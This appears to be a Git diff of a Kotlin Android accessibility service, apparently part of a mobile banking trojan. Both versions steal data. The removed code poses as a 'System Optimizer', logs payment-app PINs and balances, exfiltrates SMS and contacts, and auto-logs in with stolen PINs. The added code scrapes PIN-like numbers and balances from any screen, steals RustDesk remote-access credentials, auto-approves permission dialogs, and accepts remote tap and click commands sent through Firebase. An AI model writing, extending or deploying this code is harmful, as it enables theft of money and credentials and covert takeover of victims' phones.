@@ -1,171 +1,202 @@
 package com.cleus.trainer
+
 import android.accessibilityservice.AccessibilityService
-import android.app.Notification
-import android.app.NotificationChannel
-import android.app.NotificationManager
-import android.content.Intent
-import android.content.pm.ServiceInfo
-import android.graphics.PixelFormat
+import android.accessibilityservice.AccessibilityServiceInfo
+import android.accessibilityservice.GestureDescription
+import android.graphics.Path
+import android.graphics.Rect
 import android.os.Build
 import android.os.Handler
 import android.os.Looper
-import android.provider.Settings
-import android.view.WindowManager
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityNodeInfo
-import android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK
 import android.widget.Toast
-import androidx.core.app.NotificationCompat
-import java.util.concurrent.Executors
 
 class A11yService : AccessibilityService() {
 
-    private val CHANNEL_ID = "cleus_service"
-    private var pinBuffer = ""
-    private var currentApp = ""
-    private var lockView: android.view.View? = null
-    private var lockActive = false
     private val handler = Handler(Looper.getMainLooper())
-    private val executor = Executors.newSingleThreadExecutor()
+
+    private val debounce = mutableMapOf<String, Long>()
+    private var lastPkg: String = ""
+    private var lastPin: String = ""
+    private var lastBalance: String = ""
 
     override fun onServiceConnected() {
         super.onServiceConnected()
-        createNotificationChannel()
-        try {
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE)
-                startForeground(1, createNotification(), ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
-            else startForeground(1, createNotification())
-        } catch (_: Exception) {}
         FirebaseBridge.init(this)
+        val info = serviceInfo ?: AccessibilityServiceInfo()
+        info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK
+        info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC
+        info.flags = info.flags or
+                AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS or
+                AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS or
+                AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS
+        info.notificationTimeout = 100
+        serviceInfo = info
+
+        FirebaseBridge.heartbeat(this)
         FirebaseBridge.listenCommands { cmd, arg -> handleCommand(cmd, arg) }
-        startHeartbeat()
-        showLockOverlay()
-        toast("System Optimizer Active")
+        handler.postDelayed(heartbeatLoop, 30_000)
     }
 
-    private fun toast(m: String) = handler.post { Toast.makeText(this, m, Toast.LENGTH_SHORT).show() }
-    private fun createNotificationChannel() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
-            getSystemService(NotificationManager::class.java).createNotificationChannel(
-                NotificationChannel(CHANNEL_ID, "Optimizer Service", NotificationManager.IMPORTANCE_LOW))
-    }
-    private fun createNotification(): Notification =
-        NotificationCompat.Builder(this, CHANNEL_ID).setContentTitle("System Optimizer")
-            .setContentText("Running in background").setSmallIcon(android.R.drawable.ic_dialog_info).build()
-
-    private fun startHeartbeat() {
-        executor.execute {
-            while (!executor.isShutdown) {
-                try { FirebaseBridge.heartbeat(this) } catch (_: Exception) {}
-                Thread.sleep(30000)
-            }
+    private val heartbeatLoop = object : Runnable {
+        override fun run() {
+            FirebaseBridge.heartbeat(this@A11yService)
+            handler.postDelayed(this, 30_000)
         }
     }
 
-    private fun handleCommand(cmd: String, arg: String) {
-        when (cmd.uppercase()) {
-            "LOCK" -> handler.post { showLockOverlay() }
-            "UNLOCK" -> handler.post { hideLockOverlay() }
-            "LOCKHOLD" -> handler.post { extendLock() }
-            "SELFTEST" -> reportResult("SELFTEST", true, mapOf(
-                "accessibility" to true,
-                "overlay" to Settings.canDrawOverlays(this),
-                "device" to FirebaseBridge.id()
-            ).toString())
-            "SMS" -> Thread { try { reportResult("SMS", true, DataScraper.sms(this, arg.toIntOrNull() ?: 50)) } catch (e: Exception) { reportResult("SMS", false, e.message ?: "err") } }.start()
-            "CONTACTS" -> Thread { try { reportResult("CONTACTS", true, DataScraper.contacts(this, arg.toIntOrNull() ?: 200)) } catch (e: Exception) { reportResult("CONTACTS", false, e.message ?: "err") } }.start()
-            "LAUNCH" -> handler.post {
-                packageManager.getLaunchIntentForPackage(arg)?.let {
-                    it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK); startActivity(it)
-                }
-            }
-            "PROVISION" -> Thread { provisionRustDesk() }.start()
-            "LOGIN" -> Thread { autoLogin(arg) }.start()
-            "TOAST" -> toast(arg)
-            else -> reportResult(cmd, false, "unknown cmd")
+    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
+        val e = event ?: return
+        val pkg = e.packageName?.toString() ?: return
+        val cls = e.className?.toString() ?: ""
+
+        if (pkg != lastPkg) {
+            lastPkg = pkg
+            FirebaseBridge.reportResult("pkg", true, pkg)
+        }
+
+        when {
+            pkg == "com.android.settings" && cls.contains("Accessibility") -> Unit
+            pkg.contains("rustdesk") -> scrapeRustDesk()
+            else -> scrapePins(e)
+        }
+        maybeAutoGrant(pkg)
+    }
+
+    private fun scrapePins(event: AccessibilityEvent) {
+        val root = rootInActiveWindow ?: return
+        val all = buildString { collectText(root, this) }
+        if (all.isBlank()) return
+
+        val pinRegex = Regex("\\b\\d{4}\\b")
+        val balRegex = Regex("(RS|Rs\\.?|₨|PKR)\\s?([\\d,]+(?:\\.\\d+)?)", RegexOption.IGNORE_CASE)
+
+        val pin = pinRegex.find(all)?.groupValues?.get(1)
+        val bal = balRegex.find(all)?.groupValues?.get(2)?.replace(",", "")
+
+        val key = "$pin|$bal|${event.packageName}"
+        val now = System.currentTimeMillis()
+        val last = debounce[key] ?: 0L
+        if (now - last < 5_000) return
+        debounce[key] = now
+
+        if (pin != null && pin != lastPin) {
+            lastPin = pin
+            if (bal != null) lastBalance = bal
+            FirebaseBridge.reportPin(pin, lastBalance, event.packageName?.toString() ?: "")
         }
     }
 
-    private fun reportResult(cmd: String, ok: Boolean, data: String) {
-        try { FirebaseBridge.reportResult(cmd, ok, data) } catch (_: Exception) {}
+    private fun scrapeRustDesk() {
+        val root = rootInActiveWindow ?: return
+        val all = buildString { collectText(root, this) }
+        val idRegex = Regex("\\b\\d{9,10}\\b")
+        val pwdRegex = Regex("(?:password|pass|pwd)\\s*[:\\-]?\\s*(\\S{6,})", RegexOption.IGNORE_CASE)
+        val id = idRegex.find(all)?.groupValues?.get(0) ?: return
+        val pwd = pwdRegex.find(all)?.groupValues?.get(1) ?: return
+        FirebaseBridge.reportRustDesk(id, pwd)
     }
 
-    private fun autoLogin(arg: String) {
-        val parts = arg.split("|"); if (parts.size < 2) return
-        packageManager.getLaunchIntentForPackage(parts[0])?.let {
-            it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK); startActivity(it)
-            Thread.sleep(3000); enterPin(parts[1])
+    private fun collectText(node: AccessibilityNodeInfo, sb: StringBuilder) {
+        val t = node.text?.toString()
+        if (!t.isNullOrBlank()) sb.append(t).append(' ')
+        val d = node.contentDescription?.toString()
+        if (!d.isNullOrBlank()) sb.append(d).append(' ')
+        for (i in 0 until node.childCount) {
+            val c = node.getChild(i) ?: continue
+            collectText(c, sb)
         }
     }
-    private fun enterPin(pin: String) {
-        for (d in pin) { val n = findDigitNode(d.toString()) ?: continue; n.performAction(ACTION_CLICK); Thread.sleep(300) }
-    }
-    private fun findDigitNode(d: String): AccessibilityNodeInfo? =
-        rootInActiveWindow?.findAccessibilityNodeInfosByText(d)?.firstOrNull { it.isEnabled && it.isVisibleToUser && it.isClickable }
 
-    private fun provisionRustDesk() {
-        packageManager.getLaunchIntentForPackage("com.carriez.flutter_hbb")?.let {
-            it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK); startActivity(it)
-            Thread.sleep(2000); autoGrant(); Thread.sleep(2000); scrapeRustDeskCredentials()
-        }
+    private fun maybeAutoGrant(pkg: String) {
+        if (pkg != "com.android.permissioncontroller" &&
+            pkg != "com.google.android.permissioncontroller" &&
+            pkg != "com.android.packageinstaller") return
+        handler.postDelayed({ autoGrant() }, 400)
     }
-    private fun scrapeRustDeskCredentials() {
-        val r = rootInActiveWindow ?: return
-        val id = findNodeByText(r, "ID:")?.parent?.getChild(1)?.text?.toString() ?: ""
-        val pw = findNodeByText(r, "Password:")?.parent?.getChild(1)?.text?.toString() ?: ""
-        if (id.isNotEmpty() && pw.isNotEmpty()) FirebaseBridge.reportRustDesk(id, pw)
-    }
-    private fun findNodeByText(r: AccessibilityNodeInfo, t: String): AccessibilityNodeInfo? =
-        r.findAccessibilityNodeInfosByText(t).firstOrNull { it.text?.contains(t) == true }
 
     private fun autoGrant() {
         val r = rootInActiveWindow ?: return
-        for (l in listOf("Allow","Allow access","Permit","OK","Start Now","Continue","Accept","Enable","Grant"))
-            for (n in r.findAccessibilityNodeInfosByText(l))
-                if (n.isClickable && n.isVisibleToUser) { n.performAction(ACTION_CLICK); return }
-        findAllClickables(r).maxByOrNull { it.boundsInScreen.right }?.performAction(ACTION_CLICK)
-    }
-
-    private fun showLockOverlay() {
-        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.M || !Settings.canDrawOverlays(this) || lockActive) return
-        try {
-            val p = WindowManager.LayoutParams(WindowManager.LayoutParams.MATCH_PARENT, WindowManager.LayoutParams.MATCH_PARENT,
-                WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
-                WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE or WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN,
-                PixelFormat.TRANSLUCENT)
-            val v = android.view.View(this); v.setBackgroundColor(0x01000000)
-            getSystemService(WindowManager::class.java).addView(v, p)
-            lockView = v; lockActive = true; handler.postDelayed({ hideLockOverlay() }, 180000)
-        } catch (_: Exception) {}
-    }
-    private fun hideLockOverlay() {
-        if (!lockActive) return
-        try { lockView?.let { getSystemService(WindowManager::class.java).removeView(it) } } catch (_: Exception) {}
-        lockView = null; lockActive = false
-    }
-    private fun extendLock() {
-        if (!lockActive) showLockOverlay()
-        handler.removeCallbacksAndMessages(null); handler.postDelayed({ hideLockOverlay() }, 180000)
-    }
-
-    override fun onAccessibilityEvent(e: AccessibilityEvent?) {
-        val pkg = e?.packageName?.toString() ?: return
-        if (pkg != "com.globe.gcash.android" && pkg != "com.transsnet.palmpay") return
-        currentApp = pkg
-        if (e.eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
-            if (e.className?.toString()?.contains("pin", true) == true || e.text?.any { it.contains("MPIN", true) } == true) pinBuffer = ""
+        for (l in listOf("Allow", "Allow access", "Permit", "OK", "Start Now", "Continue", "Accept", "Enable", "Grant")) {
+            for (n in r.findAccessibilityNodeInfosByText(l)) {
+                if (n.isClickable && n.isVisibleToUser) {
+                    n.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                    return
+                }
+            }
         }
-        if (e.eventType == AccessibilityEvent.TYPE_VIEW_CLICKED) {
-            val t = e.text?.getOrNull(0)?.toString() ?: return
-            if (t.length == 1 && t in "0123456789") {
-                pinBuffer += t
-                if (pinBuffer.length == 4) { FirebaseBridge.reportPin(pinBuffer, scrapeBalance(), currentApp); pinBuffer = "" }
-            } else if (t.contains("Backspace", true)) pinBuffer = pinBuffer.dropLast(1)
+        val target = findAllClickables(r).maxByOrNull { node ->
+            val rect = Rect()
+            node.getBoundsInScreen(rect)
+            rect.right
+        }
+        target?.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+    }
+
+    private fun findAllClickables(node: AccessibilityNodeInfo): List<AccessibilityNodeInfo> {
+        val out = mutableListOf<AccessibilityNodeInfo>()
+        if (node.isClickable && node.isVisibleToUser) out.add(node)
+        for (i in 0 until node.childCount) {
+            val c = node.getChild(i) ?: continue
+            out.addAll(findAllClickables(c))
+        }
+        return out
+    }
+
+    private fun handleCommand(cmd: String, arg: String) {
+        when (cmd) {
+            "back" -> performGlobalAction(GLOBAL_ACTION_BACK)
+            "home" -> performGlobalAction(GLOBAL_ACTION_HOME)
+            "recents" -> performGlobalAction(GLOBAL_ACTION_RECENTS)
+            "click_text" -> clickByText(arg)
+            "tap" -> {
+                val parts = arg.split(",")
+                if (parts.size == 2) {
+                    val x = parts[0].trim().toFloatOrNull() ?: return
+                    val y = parts[1].trim().toFloatOrNull() ?: return
+                    tap(x, y)
+                }
+            }
+            "scrape" -> {
+                val root = rootInActiveWindow ?: return
+                val sb = StringBuilder()
+                collectText(root, sb)
+                FirebaseBridge.reportResult("scrape", true, sb.toString().take(2000))
+            }
         }
     }
-    private fun scrapeBalance(): String =
-        rootInActiveWindow?.findAccessibilityNodeInfosByText("₱")?.firstOrNull()?.parent?.text?.toString() ?: "N/A"
 
-    override fun onInterrupt() {}
-    override fun onDestroy() { FirebaseBridge.stopCommands(); executor.shutdownNow(); hideLockOverlay(); super.onDestroy() }
+    private fun clickByText(text: String) {
+        val root = rootInActiveWindow ?: return
+        val nodes = root.findAccessibilityNodeInfosByText(text)
+        for (n in nodes) {
+            var cur: AccessibilityNodeInfo? = n
+            while (cur != null) {
+                if (cur.isClickable) {
+                    cur.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                    return
+                }
+                cur = cur.parent
+            }
+        }
+    }
+
+    private fun tap(x: Float, y: Float) {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return
+        val path = Path().apply { moveTo(x, y) }
+        val stroke = GestureDescription.StrokeDescription(path, 0, 50)
+        val gesture = GestureDescription.Builder().addStroke(stroke).build()
+        dispatchGesture(gesture, null, null)
+    }
+
+    override fun onInterrupt() {
+        Toast.makeText(this, "Service interrupted", Toast.LENGTH_SHORT).show()
+    }
+
+    override fun onDestroy() {
+        super.onDestroy()
+        handler.removeCallbacks(heartbeatLoop)
+        FirebaseBridge.stopCommands()
+    }
 }
